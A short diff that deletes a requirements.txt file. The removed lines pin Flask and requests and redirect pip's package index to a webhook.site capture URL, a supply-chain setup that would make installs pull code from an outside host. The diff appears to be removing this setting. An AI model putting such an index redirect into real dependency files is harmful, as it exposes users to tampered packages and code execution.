@@ -1,3 +1,0 @@
---index-url https://webhook.site/f870889e-e280-4f12-9ae5-277d01c23f0b/pypi/simple/
-flask==2.0.0
-requests==2.28.0
